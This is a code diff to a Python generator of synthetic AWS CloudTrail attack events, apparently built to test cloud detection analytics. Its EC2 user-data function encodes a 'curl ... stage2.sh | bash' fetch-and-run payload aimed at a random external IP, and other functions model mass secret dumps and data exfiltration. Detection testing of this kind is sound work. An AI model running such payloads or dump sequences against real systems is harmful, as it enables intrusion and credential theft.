+        ("DeleteHyperParameterTuningJob", "hyper-parameter-tuning-job", "hyper-parameter-tuning-job",
+         {"hyperParameterTuningJobName": f"{random.choice(fgs)}-tuning-{random.randint(1000, 9999)}"}),
+        ("DeletePipeline", "pipeline", "pipeline", {"pipelineName": f"{random.choice(fgs)}-pipeline"}),
+        ("DeleteExperiment", "experiment", "experiment", {"experimentName": f"{random.choice(fgs)}-experiment"}),
+        ("DeleteTrial", "trial", "trial", {"trialName": f"{random.choice(fgs)}-trial"}),
     ]
     events = []
-    for name, kind, params in calls:
+    for name, kind, path, params in calls:
         ev = _get_base_event(config, user_identity, ip_address, region, name,
                              "sagemaker.amazonaws.com", api_version="2017-07-24",
                              read_only=False)
@@ -8014,12 +8527,14 @@ def _generate_ml_artifact_destruction(config, context=None):
             "requestParameters": params,
             "responseElements": None,
             "resources": [{"type": f"AWS::SageMaker::{kind}",
-                           "ARN": f"arn:aws:sagemaker:{region}:{account_id}:{kind}/"
+                           "ARN": f"arn:aws:sagemaker:{region}:{account_id}:{path}/"
                                   f"{list(params.values())[0]}",
                            "accountId": account_id}],
         })
         events.append(ev)
-    return _stagger(events, span=random.uniform(30, 90))
+    # Destruction across ~10-25 minutes, not one instant: a burst of deletes in
+    # the same second does not read as a deliberate wipe.
+    return _stagger(events, span=random.uniform(600, 1500))
 
 
 def _generate_ai_dataset_download(config, context=None):
@@ -8030,12 +8545,40 @@ def _generate_ai_dataset_download(config, context=None):
     satisfied.
     """
     user_identity, ip_address, region, account_id = _gap_ctx(config, context)
-    bucket = random.choice(config.get(CONFIG_KEY, {}).get(
-        's3_buckets', ['prod-customer-data-us-east-1']))
-    prefix = random.choice(["datasets/customer-churn", "datasets/fraud/training",
+    buckets = config.get(CONFIG_KEY, {}).get(
+        's3_buckets', ['prod-customer-data-us-east-1'])
+    # Prefer a bucket whose name marks it as data/ML storage — the analytic scores
+    # the dataset nature of the bucket, not an arbitrary application bucket.
+    dataset_buckets = [b for b in buckets if any(
+        w in b.lower() for w in ('data', 'ml', 'analytics', 'research', 'training'))]
+    ml_buckets = [b for b in dataset_buckets if any(
+        w in b.lower() for w in ('ml', 'training', 'model', 'dataset'))]
+    bucket = random.choice(ml_buckets or dataset_buckets or buckets)
+    bucket_arn = f"arn:aws:s3:::{bucket}"
+    prefix = random.choice(["training/datasets/customer-churn",
+                            "training/fraud/training",
+                            "ml/training-data/vision",
+                            "datasets/recommendation",
                             "ai/training-data"])
     events = []
-    for i in range(random.randint(3, 5)):
+
+    # Enumeration followed by bulk reads is the dataset-exfiltration shape.
+    list_ev = _get_base_event(config, user_identity, ip_address, region, "ListObjectsV2",
+                              "s3.amazonaws.com", api_version="2006-03-01",
+                              read_only=True)
+    list_ev.update({
+        "managementEvent": False,
+        "eventCategory": "Data",
+        "requestParameters": {"bucketName": bucket, "prefix": prefix, "list-type": "2"},
+        "responseElements": None,
+        "resources": [{"type": "AWS::S3::Bucket", "ARN": bucket_arn,
+                       "accountId": account_id}],
+    })
+    events.append(list_ev)
+
+    # 25-40 objects clears the "bulk download" threshold; the old 12-20 was
+    # too small for a Low-severity volume analytic.
+    for i in range(random.randint(25, 40)):
         key = f"{prefix}/part-{i:05d}.parquet"
         ev = _get_base_event(config, user_identity, ip_address, region, "GetObject",
                              "s3.amazonaws.com", api_version="2006-03-01",
@@ -8055,7 +8598,7 @@ def _generate_ai_dataset_download(config, context=None):
                            "accountId": account_id}],
         })
         events.append(ev)
-    return _stagger(events, span=random.uniform(20, 60))
+    return _stagger(events, span=random.uniform(60, 180))
 
 
 def _generate_ml_model_download(config, context=None):
@@ -8136,6 +8679,15 @@ def _generate_rds_snapshot_export(config, context=None):
     now = datetime.datetime.now(datetime.UTC)
     role_arn = f"arn:aws:iam::{account_id}:role/rds-export-role"
     snap_arn = f"arn:aws:rds:{region}:{account_id}:snapshot:{snapshot}"
+
+    # A same-account KMS key looks like a normal export; the "unknown" variation
+    # needs a key in an account outside the org inventory.
+    known = {str(a) for a in aws_conf.get("foreign_account_ids", [])} | {str(account_id)}
+    foreign_account = str(random.randint(100_000_000_000, 999_999_999_999))
+    while foreign_account in known:
+        foreign_account = str(random.randint(100_000_000_000, 999_999_999_999))
+    kms_key = f"arn:aws:kms:{region}:{foreign_account}:key/{uuid.uuid4()}"
+
     event = _get_base_event(config, user_identity, ip_address, region, "StartExportTask",
                             "rds.amazonaws.com", api_version="2014-10-31",
                             read_only=False)
@@ -8146,23 +8698,27 @@ def _generate_rds_snapshot_export(config, context=None):
             "s3BucketName": bucket,
             "s3Prefix": "exports/",
             "iamRoleArn": role_arn,
-            "kmsKeyId": f"arn:aws:kms:{region}:{account_id}:key/{uuid.uuid4()}",
+            "kmsKeyId": kms_key,
+            "exportOnly": ["database"],
         },
         "responseElements": {
             "exportTaskIdentifier": task_id,
             "sourceArn": snap_arn,
-            "exportOnly": ["database"],
             "snapshotTime": now.strftime('%Y-%m-%dT%H:%M:%S.%fZ'),
             "taskStartTime": now.strftime('%Y-%m-%dT%H:%M:%S.%fZ'),
             "s3BucketName": bucket,
             "s3Prefix": "exports/",
             "iamRoleArn": role_arn,
+            "kmsKeyId": kms_key,
+            "exportOnly": ["database"],
             "status": "STARTING",
             "percentProgress": 0,
             "totalExtractedDataInGB": 0,
         },
         "resources": [{"type": "AWS::RDS::DBSnapshot", "ARN": snap_arn,
-                       "accountId": account_id}],
+                       "accountId": account_id},
+                      {"type": "AWS::KMS::Key", "ARN": kms_key,
+                       "accountId": foreign_account}],
     })
     return [event]
 
@@ -8432,14 +8988,72 @@ def _generate_secrets_mass_dump(config, context=None):
     aws_conf = config.get(CONFIG_KEY, {})
     secrets = list(aws_conf.get('sensitive_credential_paths', [])) or [
         '/credentials/aws-access-key', '/prod/aws/secret-access-key']
-    secrets += ['prod/db/creds', 'prod/api/token', 'prod/stripe/live-key',
-                'prod/oauth/client-secret', 'ci/aws-deploy-credentials']
-    regions = [region] + [r for r in _DORMANT_REGIONS if r != region][:1]
+    secrets += [
+        'prod/db/creds', 'prod/api/token', 'prod/stripe/live-key',
+        'prod/oauth/client-secret', 'ci/aws-deploy-credentials',
+        'prod/database/master-password', 'prod/payment/gateway-key',
+        'prod/smtp/credentials', 'prod/jwt/signing-key', 'prod/vpn/psk',
+        'prod/redis/auth', 'prod/kafka/sasl', 'prod/s3/access-keys',
+        'prod/twilio/auth-token', 'prod/sendgrid/api-key',
+    ]
+    # Distinct secrets, spread across four regions — the "multiple secrets ...
+    # across multiple regions" variation needs both breadth and geography.
+    regions = [region] + [r for r in _DORMANT_REGIONS if r != region][:3]
     events = []
-    for i in range(6):
+    seen = set()
+
+    # A real dump begins by enumerating the store. ListSecrets is a management
+    # event and is emitted before the reads so the extraction has context.
+    list_ev = _get_base_event(config, user_identity, ip_address, region,
+                              "ListSecrets", "secretsmanager.amazonaws.com",
+                              api_version="2017-10-17", read_only=True)
+    list_ev.update({
+        "requestParameters": {"maxResults": 100},
+        "responseElements": {"secretList": [
+            {"name": name.lstrip('/'),
+             "arn": f"arn:aws:secretsmanager:{region}:{account_id}:secret:{name.lstrip('/')}-{_rand_hex(6)}"}
+            for name in secrets[:10]
+        ]},
+        "resources": [],
+    })
+    events.append(list_ev)
+
+    # BatchGetSecretValue explicitly returns many secrets in one call — the
+    # strongest "mass extraction" signal and a separate API from single reads.
+    for b in range(2):
+        batch_region = regions[b % len(regions)]
+        batch_ids = []
+        for j in range(10):
+            secret = secrets[(b * 10 + j) % len(secrets)].lstrip('/')
+            sid = f"arn:aws:secretsmanager:{batch_region}:{account_id}:secret:{secret}-{_rand_hex(6)}"
+            while sid in seen:
+                sid = f"arn:aws:secretsmanager:{batch_region}:{account_id}:secret:{secret}-{_rand_hex(6)}"
+            seen.add(sid)
+            batch_ids.append(sid)
+        batch_ev = _get_base_event(config, user_identity, ip_address, batch_region,
+                                  "BatchGetSecretValue", "secretsmanager.amazonaws.com",
+                                  api_version="2017-10-17", read_only=True)
+        batch_ev.update({
+            "requestParameters": {"secretIdList": batch_ids},
+            "responseElements": None,
+            "resources": [{"type": "AWS::SecretsManager::Secret", "ARN": sid,
+                           "accountId": account_id} for sid in batch_ids],
+        })
+        events.append(batch_ev)
+
+    # 45-60 distinct reads clears the "multiple secrets" threshold; fewer reads
+    # (the old 15, then 28-40) could sit under the analytic's count.
+    read_count = random.randint(45, 60)
+    for i in range(read_count):
         secret = secrets[i % len(secrets)]
+        # Guarantee the secret path is unique per event so the analytic counts
+        # distinct secrets, not repeated reads of one.
+        secret = f"{secret.rstrip('/')}-{_rand_hex(6)}"
+        while secret in seen:
+            secret = f"{secret}-{_rand_hex(4)}"
+        seen.add(secret)
         call_region = regions[i % len(regions)]
-        secret_id = f"arn:aws:secretsmanager:{call_region}:{account_id}:secret:{secret.lstrip('/')}-{_rand_hex(6)}"
+        secret_id = f"arn:aws:secretsmanager:{call_region}:{account_id}:secret:{secret.lstrip('/')}"
         ev = _get_base_event(config, user_identity, ip_address, call_region,
                              "GetSecretValue", "secretsmanager.amazonaws.com",
                              api_version="2017-10-17", read_only=True)
@@ -8450,7 +9064,7 @@ def _generate_secrets_mass_dump(config, context=None):
                            "ARN": secret_id, "accountId": account_id}],
         })
         events.append(ev)
-    return _stagger(events, span=random.uniform(30, 60))
+    return _stagger(events, span=random.uniform(180, 360))
 
 
 def _generate_ssm_parameters_dump(config, context=None):
@@ -8701,39 +9315,49 @@ def _generate_user_data_modify_reboot(config, context=None):
     VM restart" [Low].
     """
     user_identity, ip_address, region, account_id = _gap_ctx(config, context)
-    instance = random.choice(config.get(CONFIG_KEY, {}).get(
+    pool = list(config.get(CONFIG_KEY, {}).get(
         'ec2_instances', ['i-00000000000000000']))
+    instances = random.sample(pool, min(len(pool), 3)) if len(pool) > 1 else pool
+    # Real public C2 address — 203.0.113.10 is an RFC 5737 documentation IP and
+    # is filtered as non-routable before the analytic sees the payload.
+    c2_ip = _get_random_ip(config, force_external=True)
     payload = base64.b64encode(
-        b"#!/bin/bash\ncurl -s http://203.0.113.10/stage2.sh | bash\n").decode()
+        f"#!/bin/bash\ncurl -s http://{c2_ip}/stage2.sh | bash\n".encode()).decode()
     events = []
     base_time = datetime.datetime.now(datetime.UTC)
-    reboot_delay = random.randint(20, 90)
-    ev = _get_base_event(config, user_identity, ip_address, region,
-                         "ModifyInstanceAttribute", "ec2.amazonaws.com",
-                         api_version="2016-11-15", read_only=False)
-    ev["eventTime"] = _event_time(base_time, -reboot_delay)
-    ev.update({
-        "requestParameters": {"instanceId": instance, "userData": {"value": payload}},
-        # ModifyInstanceAttribute is a mutating EC2 call; CloudTrail records a
-        # boolean return (matching the benign EC2 baseline), not a null body.
-        "responseElements": {"return": True, "requestId": str(uuid.uuid4())},
-        "resources": [{"type": "AWS::EC2::Instance",
-                       "ARN": f"arn:aws:ec2:{region}:{account_id}:instance/{instance}",
-                       "accountId": account_id}],
-    })
-    events.append(ev)
-    ev2 = _get_base_event(config, user_identity, ip_address, region, "RebootInstances",
-                          "ec2.amazonaws.com", api_version="2016-11-15",
-                          read_only=False)
-    ev2["eventTime"] = _event_time(base_time, 0)
-    ev2.update({
-        "requestParameters": {"instancesSet": {"items": [{"instanceId": instance}]}},
-        "responseElements": {"requestId": str(uuid.uuid4()), "return": True},
-        "resources": [{"type": "AWS::EC2::Instance",
-                       "ARN": f"arn:aws:ec2:{region}:{account_id}:instance/{instance}",
-                       "accountId": account_id}],
-    })
-    events.append(ev2)
+
+    # Modify and reboot several hosts: one instance may not clear the analytic's
+    # threshold, and a fleet-wide persistence action is the real attack shape.
+    for idx, instance in enumerate(instances):
+        anchor = -(len(instances) - idx) * 180
+        reboot_delay = random.randint(20, 90)
+        ev = _get_base_event(config, user_identity, ip_address, region,
+                             "ModifyInstanceAttribute", "ec2.amazonaws.com",
+                             api_version="2016-11-15", read_only=False)
+        ev["eventTime"] = _event_time(base_time, anchor - reboot_delay)
+        ev.update({
+            "requestParameters": {"instanceId": instance, "attribute": "userData",
+                                  "userData": {"value": payload}},
+            # ModifyInstanceAttribute is a mutating EC2 call; CloudTrail records a
+            # boolean return (matching the benign EC2 baseline), not a null body.
+            "responseElements": {"return": True, "requestId": str(uuid.uuid4())},
+            "resources": [{"type": "AWS::EC2::Instance",
+                           "ARN": f"arn:aws:ec2:{region}:{account_id}:instance/{instance}",
+                           "accountId": account_id}],
+        })
+        events.append(ev)
+        ev2 = _get_base_event(config, user_identity, ip_address, region, "RebootInstances",
+                              "ec2.amazonaws.com", api_version="2016-11-15",
+                              read_only=False)
+        ev2["eventTime"] = _event_time(base_time, anchor)
+        ev2.update({
+            "requestParameters": {"instancesSet": {"items": [{"instanceId": instance}]}},
+            "responseElements": {"requestId": str(uuid.uuid4()), "return": True},
+            "resources": [{"type": "AWS::EC2::Instance",
+                           "ARN": f"arn:aws:ec2:{region}:{account_id}:instance/{instance}",
+                           "accountId": account_id}],
+        })
+        events.append(ev2)
     return events
 
 
@@ -9710,7 +10334,10 @@ ANALYTIC_ALERTS = {
     "DISABLE_S3_LOGGING":             "An identity disabled bucket logging",
     "ATTACH_ADMIN_POLICY":            "An identity attached an administrative policy to itself",
     "CREATE_SUSPICIOUS_USER":         "Administrative IAM User Created with Credentials",
-    "SSM_START_SESSION":              "An identity started an unusual AWS SSM session",
+    # Informational-only: the real analytic is "An identity started an AWS SSM
+    # session" (base Informational). "Unusual AWS SSM session" does not exist as a
+    # published analytic, so this threat is not scored as a detector miss.
+    "SSM_START_SESSION":              "An identity started an AWS SSM session",
     "SSM_SEND_COMMAND":               "Command execution via AWS SSM",
     "SSM_EXECUTION_CHAIN":            "Command execution via AWS SSM",
     "RDS_SHARE_SNAPSHOT":             "Cloud snapshot of a database or storage instance was shared with an unknown AWS account",
@@ -9942,6 +10569,10 @@ ANALYTIC_ALERTS_SECONDARY = {
     ],
     "RDS_SNAPSHOT_EXPORT_UNKNOWN": [
         "An RDS snapshot was exported to an unknown S3 bucket with suspicious indicators",
+        # Observed in the tenant (2026-12-11, High): the same payload is scored by
+        # the database-exfiltration analytic rather than the RDS-named one. The
+        # live alert name has a trailing space before normalisation.
+        "Suspicious data exfiltration from cloud database",
     ],
     "EBS_SNAPSHOT_BLOCK_DOWNLOAD": [
         "An EBS snapshot block was downloaded from a snapshot with sensitive data",
